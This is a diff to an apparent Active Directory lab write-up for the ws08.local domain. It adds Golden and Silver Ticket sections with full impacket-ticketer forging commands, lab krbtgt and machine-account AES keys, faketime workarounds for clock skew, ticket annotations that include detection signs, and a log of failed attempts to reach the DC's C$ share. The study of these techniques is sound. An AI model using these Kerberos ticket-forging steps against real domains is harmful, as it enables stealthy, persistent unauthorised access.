@@ -241,8 +241,96 @@ WS08-DC$:aes256-cts-hmac-sha1-96:6aeaff68357aea217ac90d7591c108a0ba45f679b9650fb
 DCSync is difficult to detect because it abuses a legitimate Active Directory feature rather than exploiting a vulnerability. The MS-DRSR (Directory Replication Service Remote Protocol) is the same protocol domain controllers use to replicate directory changes between each other. When `impacket-secretsdump` runs as `svc_backup`, it sends a valid replication request over the network. No code executes on the DC, no files are written, no services are installed. To a network monitor, the traffic looks identical to routine DC synchronization. The only anomaly is that the source of the replication request is a workstation, not a domain controller. Without specific monitoring for Event ID 4662, this attack is effectively invisible.
 
 ## Golden Ticket
+To work around time skew we need to use faketime<br>
+Get time from RDP
+```
+net time \\ws08-dc
+```
+<img width="458" height="90" alt="{B8B270D1-6F40-4BF0-A61B-C1148A7ABCA9}" src="https://github.com/user-attachments/assets/9bb17c2d-fb27-4049-b3cb-6e666481fc44" />
+
+
+Forge golden Ticket
+```
+faketime 'YYYY-MM-DD HH:MM:00' impacket-ticketer \
+# Replace date and time with DC date and time
+    -aesKey e6c098c63b3bdda30bfc64da76890b37dd10608adc2fb556feb534b921ca2e30 \
+    -domain-sid S-1-5-21-308431957-3598334045-657958698 \
+    -domain ws08.local -user-id 500 -groups 512 Administrator
+```
+<img width="636" height="314" alt="{AA277554-F291-4814-9187-D6228A6CA1B8}" src="https://github.com/user-attachments/assets/06dd2d0c-d51f-4c50-abb3-dcf468111181" /><br>
+
+Inspect forged ticket
+```
+faketime 'YYYY-MM-DD HH:MM:00' impacket-describeTicket Administrator.ccache
+```
+<img width="765" height="402" alt="{9885C8C9-8DB7-4B37-B47A-3CBFB9832D10}" src="https://github.com/user-attachments/assets/5f4ada99-a0d6-4366-b9e7-198696da22c4" /><br>
+### Annotation table
+Field | Value | Meaning 
+-- | -- | -- 
+Ticket Session Key | 5650545369454a565a617... | Random session key embedded in the forged ticket. Generated locally, never issued by a real KDC
+User Name | Administrator | Forged identity 
+User Realm | WS08.LOCAL | Target domain written into the PAC by the attacker
+Service Name | krbtgt/WS08.LOCAL | Confirms this is a TGT (Ticket Granting Ticket), not a service ticket
+Start Time | 08/12/2026 06:18:01 AM | Matches faketime used during forgery — not tied to any KDC issuance
+End Time | 05/12/2036 06:18:01 AM | 10-year lifetime. primary detection signature
+RenewTill | 05/12/2036 06:18:01 AM | Also 10 years
+Flags | forwardable, proxiable, renewable, initial, pre_authent | Standard TGT flags; attacker sets these freely
+KeyType | aes256_cts_hmac_sha1_96 | Signed with the real krbtgt AES256 key extracted via DCSync
+Encryption type (inner) | aes256_cts_hmac_sha1_96 (etype 18) | AES256 required, this KDC rejects RC4 (etype 23) Golden Tickets
+
+
+Could not get C$ listing no matter what. Spent 4 hours and numerous methods<br>
+What did not work:
+1. `printf-pipe` smbclient format --> `KRB_AP_ERR_SKEW` (clock skew too great)
+2. `impacket-smbclient -target-ip flag` --> list index out of range (known Python/impacket bug when combining -k and -target-ip)
+3. `impacket-wmiexec` with forged ticket --> `KRB_AP_ERR_SKEW` 
+4. `faketime` matching DC's displayed time (across 2 hours of attempts with different syntaxes) -->  `KRB_AP_ERR_SKEW `
+5. `TZ=UTC` on `wmiexec`/`smbclient` --> `KRB_AP_ERR_SKEW`
+6. Windows/kiwi --> Access is denied
+   * `golden_ticket_create`
+   * `kerberos_ticket_use`
+   * `dir \\ws08-dc.ws08.local\c$`
+7. `net use Z: \\ws08-dc.ws08.local\c$` --> "specified network password is not correct"
 
 ## Silver Ticket
+Get DC current time
+```
+net time \\ws08-dc
+```
+<img width="449" height="87" alt="{213D65AA-839B-46C4-AB05-230A5B878804}" src="https://github.com/user-attachments/assets/ad837928-5fbd-44bc-8e3f-dc4f10ceb9c9" /><br>
+
+Forge Silver Ticket
+```
+faketime 'YYYY-MM-DD HH:MM:00' impacket-ticketer \
+    -aesKey 6aeaff68357aea217ac90d7591c108a0ba45f679b9650fb511718b6674dff2f7 \
+    -domain-sid S-1-5-21-308431957-3598334045-657958698 \
+    -domain ws08.local \
+    -user-id 500 -groups 512 \
+    -spn cifs/ws08-dc.ws08.local \
+    Administrator
+```
+> Replace date and time with DC date and time
+<img width="639" height="363" alt="{6AE7ED4F-3683-4B9E-928A-4D645A727362}" src="https://github.com/user-attachments/assets/1ab21c39-5828-4b86-b6ca-844a7106d99c" /><br>
+
+Inspect 
+```
+faketime 'YYYY-MM-DD HH:MM:00' impacket-describeTicket Administrator.ccache
+```
+<img width="762" height="426" alt="{6564CE4C-C0D2-4F81-9091-FA51A173E6B2}" src="https://github.com/user-attachments/assets/38e40f1c-19d4-45a2-80ac-b88626d550c1" /><br>
+Service Name: cifs/ws08-dc.ws08.local<br>
+Encryption type: aes256_cts_hmac_sha1_96 (etype 18)<br>
+
+Attempt C$
+```
+export KRB5CCNAME=/tmp/Administrator.ccache
+printf 'use c$\nls\nexit\n' | faketime '2026-12-08 06:XX:XX' \
+    impacket-smbclient -k -no-pass ws08-dc.ws08.local -target-ip 192.168.77.53
+```
+<img width="764" height="160" alt="{D5DAAE51-8DB1-4F6A-98A5-D6E5BE3FED91}" src="https://github.com/user-attachments/assets/fce56c5f-22aa-4702-a199-d545bd011628" /><br>
+> STATUS_MORE_PROCESSING_REQUIRED is an expected error
+
+### Golden vs Silver Tickets
+A Golden Ticket is a forged Ticket Granting Ticket (TGT) signed with the `krbtgt` account's AES256 key. Because the KDC uses `krbtgt` to validate all TGTs, a Golden Ticket grants access to any service in the domain. The attacker presents it to the KDC to obtain a legitimate-looking service ticket for any target. A Silver Ticket, by contrast, is a forged service ticket (TGS) signed directly with a specific service account's key (WS08-DC$ key extracted via DCSync). It is scoped to a single service (`cifs/ws08-dc.ws08.local`) and is presented directly to that service, bypassing the KDC entirely. This makes Silver Tickets significantly stealthier: no Kerberos event logs are generated on the domain controller during use. The tradeoff is scope. A Golden Ticket is a master key to the domain, while a Silver Ticket is a persistent, per-service backdoor that survives any password reset except the targeted service account's own.
 
 # Part 4 - Post-Ex & Defense
 ## Post Exploitation
